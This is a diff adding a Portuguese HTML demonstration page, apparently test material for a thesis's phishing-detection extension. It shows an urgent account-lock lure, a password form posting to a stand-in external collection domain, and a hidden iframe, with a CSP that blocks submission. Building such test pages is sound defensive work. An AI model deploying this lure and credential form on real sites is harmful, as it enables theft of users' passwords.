@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; frame-src about:; form-action 'none'; base-uri 'none'" />
+  <title>Confirme seus dados urgentemente - Verificação de Conta</title>
+  <style>
+    body { font-family: -apple-system, Arial, sans-serif; max-width: 380px; margin: 60px auto; color: #1f2a24; }
+    .card { border: 1px solid #dfe4df; border-radius: 10px; padding: 24px; }
+    label { display: block; font-size: 13px; margin: 12px 0 4px 0; }
+    input { width: 100%; padding: 8px; border: 1px solid #ccc; border-radius: 6px; box-sizing: border-box; }
+    button { margin-top: 16px; width: 100%; padding: 10px; background: #791f1f; color: #fff; border: none; border-radius: 6px; cursor: pointer; }
+    .urgent { color: #791f1f; font-weight: 600; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <h2>Verificação urgente de conta</h2>
+  <div class="card">
+    <p class="urgent">Sua conta será bloqueada em 24 horas. Confirme seus dados para evitar o bloqueio.</p>
+    <p style="font-size:12px;color:#5f6b63">
+      Página de demonstração — simula, de forma controlada e apenas para fins acadêmicos, indicadores
+      típicos de phishing (formulário de senha enviando dados a um domínio externo e um iframe oculto),
+      usada nos testes técnicos da seção 5.4 do TCC. Não insira dados reais. O envio é impedido pela política CSP, mesmo sem a extensão.
+    </p>
+
+    <!-- Formulário com campo de senha enviando para domínio DIFERENTE do exibido:
+         deve disparar o indicador "external-credential-form" -->
+    <form action="http://coleta-dados-demo.example/collect" method="post">
+      <label for="user">Usuário</label>
+      <input id="user" type="text" name="user" autocomplete="off" />
+      <label for="pass">Senha</label>
+      <input id="pass" type="password" name="pass" autocomplete="off" />
+      <button type="submit">Confirmar dados</button>
+    </form>
+  </div>
+
+  <!-- Iframe oculto: deve disparar o indicador "hidden-iframe" -->
+  <iframe src="about:blank" style="opacity:0;width:1px;height:1px;border:0;" title="oculto"></iframe>
+</body>
+</html>
